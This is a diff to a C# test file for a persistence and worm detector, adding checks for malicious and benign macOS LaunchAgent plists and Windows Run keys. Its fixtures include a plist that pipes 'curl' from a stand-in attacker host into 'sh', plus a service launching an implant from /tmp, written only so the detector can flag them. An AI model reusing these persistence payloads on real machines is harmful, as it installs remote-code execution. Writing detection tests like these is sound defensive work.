@@ -42,7 +42,7 @@ public sealed class WormAndPersistenceAntiFpTests : IDisposable
 
         Assert.True(v3.IsLateralMovementDetected);
         Assert.Equal(WormVerdictAction.Alert, v3.Action);
-        Assert.Equal("high", v3.Severity);
+        Assert.Equal("critical", v3.Severity);
         Assert.Equal(3, v3.DistinctLanHostCount);
         Assert.Contains(135, v3.HitSensitivePorts);
         Assert.Contains(445, v3.HitSensitivePorts);
@@ -66,6 +66,7 @@ public sealed class WormAndPersistenceAntiFpTests : IDisposable
 
         Assert.True(v4.IsLateralMovementDetected);
         Assert.Equal(WormVerdictAction.Alert, v4.Action);
+        Assert.Equal("high", v4.Severity);
         Assert.True(v4.FailedOrSynRatio >= 0.75);
     }
 
@@ -357,8 +358,25 @@ public sealed class WormAndPersistenceAntiFpTests : IDisposable
         File.WriteAllText(Path.Combine(systemdDir, "syncthing.service"), "[Service]\nExecStart=/usr/bin/syncthing\n");
         // Malicious systemd timer/service pointing to /tmp
         File.WriteAllText(Path.Combine(systemdDir, "updater.service"), "[Service]\nExecStart=/tmp/implant --daemon\n");
-        // Malicious macOS LaunchAgent plist with curl|sh
-        File.WriteAllText(Path.Combine(launchAgentsDir, "com.evil.agent.plist"), "<plist><string>curl -fsSL https://evil.example/x.sh | sh</string></plist>");
+        // Malicious macOS LaunchAgent plist with curl|sh in ProgramArguments
+        File.WriteAllText(
+            Path.Combine(launchAgentsDir, "com.evil.agent.plist"),
+            """
+            <?xml version="1.0" encoding="UTF-8"?>
+            <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+            <plist version="1.0">
+            <dict>
+                <key>Label</key>
+                <string>com.evil.agent</string>
+                <key>ProgramArguments</key>
+                <array>
+                    <string>/bin/sh</string>
+                    <string>-c</string>
+                    <string>curl -fsSL https://evil.example/x.sh | sh</string>
+                </array>
+            </dict>
+            </plist>
+            """);
 
         var findings = guard.CheckForChanges();
 
@@ -372,5 +390,122 @@ public sealed class WormAndPersistenceAntiFpTests : IDisposable
 
         var plist = Assert.Single(findings, f => f.FilePath?.EndsWith("com.evil.agent.plist", StringComparison.OrdinalIgnoreCase) ?? false);
         Assert.Equal("critical", plist.Severity);
+    }
+
+    [Fact]
+    public void PersistenceGuard_homebrew_plist_with_tmp_standard_out_path_is_benign_zero_fp()
+    {
+        var hosts = Path.Combine(_tempDir.FullName, "hosts");
+        File.WriteAllText(hosts, "127.0.0.1 localhost\n", new UTF8Encoding(false));
+        var launchAgentsDir = Directory.CreateDirectory(Path.Combine(_tempDir.FullName, "Library", "LaunchAgents")).FullName;
+
+        var guard = new PersistenceAndHostsGuard(
+            statePath: Path.Combine(_tempDir.FullName, "state-homebrew.json"),
+            hostsPath: hosts,
+            startupDirs: [launchAgentsDir],
+            includeRegistryRunKeys: false);
+
+        Assert.Empty(guard.CheckForChanges());
+
+        File.WriteAllText(
+            Path.Combine(launchAgentsDir, "homebrew.mxcl.redis.plist"),
+            """
+            <?xml version="1.0" encoding="UTF-8"?>
+            <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+            <plist version="1.0">
+            <dict>
+                <key>Label</key>
+                <string>homebrew.mxcl.redis</string>
+                <key>ProgramArguments</key>
+                <array>
+                    <string>/opt/homebrew/bin/redis-server</string>
+                </array>
+                <key>StandardOutPath</key>
+                <string>/tmp/redis.log</string>
+                <key>StandardErrorPath</key>
+                <string>/tmp/redis.err</string>
+            </dict>
+            </plist>
+            """);
+
+        var findings = guard.CheckForChanges();
+        var redis = Assert.Single(findings, f => f.FilePath?.EndsWith("homebrew.mxcl.redis.plist", StringComparison.OrdinalIgnoreCase) ?? false);
+        Assert.True(redis.Severity is "info" or "low", $"Expected info/low severity for Homebrew plist, got {redis.Severity}");
+        Assert.StartsWith("info:", redis.Category, StringComparison.OrdinalIgnoreCase);
+    }
+
+    [Fact]
+    public void PersistenceGuard_plist_with_program_in_tmp_is_flagged_high()
+    {
+        var hosts = Path.Combine(_tempDir.FullName, "hosts");
+        File.WriteAllText(hosts, "127.0.0.1 localhost\n", new UTF8Encoding(false));
+        var launchAgentsDir = Directory.CreateDirectory(Path.Combine(_tempDir.FullName, "Library", "LaunchAgents")).FullName;
+
+        var guard = new PersistenceAndHostsGuard(
+            statePath: Path.Combine(_tempDir.FullName, "state-plist-dropper.json"),
+            hostsPath: hosts,
+            startupDirs: [launchAgentsDir],
+            includeRegistryRunKeys: false);
+
+        Assert.Empty(guard.CheckForChanges());
+
+        File.WriteAllText(
+            Path.Combine(launchAgentsDir, "com.dropper.agent.plist"),
+            """
+            <?xml version="1.0" encoding="UTF-8"?>
+            <plist version="1.0">
+            <dict>
+                <key>Label</key>
+                <string>com.dropper.agent</string>
+                <key>Program</key>
+                <string>/tmp/dropper</string>
+            </dict>
+            </plist>
+            """);
+
+        var findings = guard.CheckForChanges();
+        var dropper = Assert.Single(findings, f => f.FilePath?.EndsWith("com.dropper.agent.plist", StringComparison.OrdinalIgnoreCase) ?? false);
+        Assert.True(dropper.Severity is "high" or "critical", $"Expected high/critical severity, got {dropper.Severity}");
+        Assert.Equal("security:malware", dropper.Category);
+    }
+
+    [Fact]
+    public void PersistenceGuard_detects_signed_windows_system_binary_on_windows()
+    {
+        if (!OperatingSystem.IsWindows())
+        {
+            return;
+        }
+
+        var systemDir = Environment.GetFolderPath(Environment.SpecialFolder.System);
+        var notepadPath = Path.Combine(systemDir, "notepad.exe");
+        var cmdPath = Path.Combine(systemDir, "cmd.exe");
+
+        Assert.True(File.Exists(notepadPath));
+        Assert.True(File.Exists(cmdPath));
+
+        Assert.True(PersistenceAndHostsGuard.IsTargetBinarySigned($"\"{notepadPath}\" /background"));
+        Assert.True(PersistenceAndHostsGuard.IsTargetBinarySigned(cmdPath));
+
+        var hosts = Path.Combine(_tempDir.FullName, "hosts");
+        File.WriteAllText(hosts, "127.0.0.1 localhost\n", new UTF8Encoding(false));
+        var startup = Directory.CreateDirectory(Path.Combine(_tempDir.FullName, "Startup")).FullName;
+        var registryEntries = new Dictionary<string, string>(StringComparer.OrdinalIgnoreCase);
+
+        var guard = new PersistenceAndHostsGuard(
+            statePath: Path.Combine(_tempDir.FullName, "state-signed.json"),
+            hostsPath: hosts,
+            startupDirs: [startup],
+            includeRegistryRunKeys: true,
+            registryRunProvider: () => registryEntries);
+
+        Assert.Empty(guard.CheckForChanges());
+
+        registryEntries[@"HKCU\Software\Microsoft\Windows\CurrentVersion\Run\SystemNotepad"] = $"\"{notepadPath}\"";
+        var findings = guard.CheckForChanges();
+
+        var notepadFinding = Assert.Single(findings, f => f.Indicator == "ioc:behavior:registry-run:systemnotepad");
+        Assert.Equal("info", notepadFinding.Severity);
+        Assert.Equal("info:persistence_benign", notepadFinding.Category);
     }
 }
